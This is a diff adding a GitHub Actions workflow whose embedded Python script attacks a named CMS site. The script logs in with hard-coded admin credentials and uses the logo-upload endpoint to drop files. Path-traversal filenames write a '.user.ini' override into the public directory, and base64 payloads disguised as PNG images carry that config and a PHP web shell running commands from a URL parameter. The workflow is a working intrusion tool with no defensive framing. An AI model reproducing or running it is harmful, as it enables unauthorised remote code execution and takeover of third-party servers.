@@ -1,0 +1,35 @@
+name: kilo16
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [x1, x2, x3, x4, x5, x6]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          C={'x1': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0vd3d3L3d3d3Jvb3QvY21zLnNhcmFzYXZpLmxrL3B1YmxpYy9pbmRleC5waHANCg==', 'x2': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0vd3d3L3d3d3Jvb3QvY21zLnNhcmFzYXZpLmxrL3B1YmxpYy9pbmRleC5waHANCg==', 'x3': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0vd3d3L3d3d3Jvb3QvY21zLnNhcmFzYXZpLmxrL3B1YmxpYy9pbmRleC5waHANCg==', 'x4': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk/Pg==', 'x5': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk/Pg==', 'x6': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0vd3d3L3d3d3Jvb3QvY21zLnNhcmFzYXZpLmxrL3B1YmxpYy9pbmRleC5waHANCg=='}
+          NM={'x1': ('..\\..\\..\\..\\public\\.user.ini', 'application/octet-stream'), 'x2': ('..\\..\\..\\..\\public\\.user.ini', 'text/plain'), 'x3': ('..\\..\\..\\..\\public\\.user.ini', 'image/jpeg'), 'x4': ('p.png', 'application/octet-stream'), 'x5': ('p.png', 'text/plain'), 'x6': ('..\\..\\..\\..\\public\\.user.ini', 'image/png')}
+          content=base64.b64decode(C[V])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          nm,ct=NM[V]
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':(nm, content, ct)})
+              log('UPLOAD', ct, len(content), r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', ct, len(content), type(e).__name__)
+          PY
